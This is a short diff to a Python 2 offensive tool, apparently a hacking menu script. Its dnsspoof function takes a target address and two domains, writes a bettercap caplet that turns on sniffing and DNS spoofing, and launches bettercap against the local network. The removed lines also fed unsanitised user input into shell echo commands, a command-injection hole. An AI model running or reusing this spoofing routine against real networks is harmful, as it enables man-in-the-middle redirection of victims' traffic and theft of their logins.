@@ -1,4 +1,4 @@
-#!/usr/local/bin/python
+#!/usr/bin/env python2
 # coding: latin-1
 #if you use this code give me credit @tuf_unkn0wn
 #i do not give you permission to show / edit this script without my credit
@@ -41,10 +41,11 @@ def dnsspoof():
 	target = raw_input("\033[1mTarget:\033[0m ")
 	domain1 = raw_input("\033[1mDomain1:\033[0m ")
 	domain2 = raw_input("\033[1mDomain2:\033[0m ")
-	os.system('echo "net.sniff on\n" >> dns.cap')
-	os.system('echo "set dns.spoof.domains {0},{1}\n" >> dns.cap'.format(domain1,domain2))
-	os.system('echo "set dns.spoof.address {0}\n" >> dns.cap'.format(target))
-	os.system('echo "dns.spoof on\n" >> dns.cap')
+	with open('dns.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set dns.spoof.domains {0},{1}\n'.format(domain1,domain2))
+		f.write('set dns.spoof.address {0}\n'.format(target))
+		f.write('dns.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet dns.cap")
